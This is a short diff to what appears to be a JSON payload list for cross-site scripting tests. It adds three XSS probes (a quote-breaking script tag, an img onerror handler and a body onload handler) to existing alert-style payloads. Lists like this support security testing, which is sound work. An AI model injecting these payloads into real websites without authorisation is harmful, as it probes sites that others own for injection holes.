@@ -10,7 +10,10 @@
   },
   "payloads": [
     "<script>alert('XSS')</script>",
+    "\"><script>alert(1)</script>",
     "\"><svg/onload=alert(1)>",
+    "<img src=x onerror=alert(1)>",
+    "<body onload=alert(1)>",
     "javascript:alert(1)",
     "'-prompt(1)-'"
   ]
